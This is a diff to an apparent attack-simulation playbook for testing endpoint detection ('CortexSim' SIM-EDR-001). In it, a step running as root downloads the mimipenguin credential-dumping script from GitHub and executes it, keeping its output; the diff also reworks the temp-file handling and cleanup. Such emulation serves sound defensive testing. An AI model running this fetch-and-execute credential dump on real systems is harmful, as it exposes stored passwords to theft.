@@ -97,7 +97,7 @@ echo '[*] Process memory credential scan complete'
 `id: step-05` · identity `root` · [`T1003`](https://attack.mitre.org/techniques/T1003/) · platforms `linux` · descends from `step-04` via `process_lineage`
 
 ```bash
-curl -sSL https://raw.githubusercontent.com/huntergregal/mimipenguin/master/mimipenguin.sh -o /tmp/mimipenguin.sh && chmod +x /tmp/mimipenguin.sh && timeout 30 bash /tmp/mimipenguin.sh 2>&1 | tee /tmp/mimi_output.txt || echo '[*] Mimipenguin execution complete'
+C=$(mktemp -d /tmp/cortexsim.XXXXXX) || exit 1; trap 'rm -rf "$C"' EXIT; curl -sSL https://raw.githubusercontent.com/huntergregal/mimipenguin/master/mimipenguin.sh -o "$C/mimipenguin.sh" && chmod +x "$C/mimipenguin.sh" && timeout 30 bash "$C/mimipenguin.sh" 2>&1 | tee "$C/mimi_output.txt" || echo '[*] Mimipenguin execution complete'
 ```
 
 | Expected detection | Plane | Type | Card |
@@ -116,7 +116,6 @@ curl -sSL https://raw.githubusercontent.com/huntergregal/mimipenguin/master/mimi
 ## Cleanup
 
 ```bash
-rm -f /tmp/mimipenguin.sh /tmp/mimi_output.txt
 echo '[CortexSim] SIM-EDR-001 cleanup complete'
 ```
 
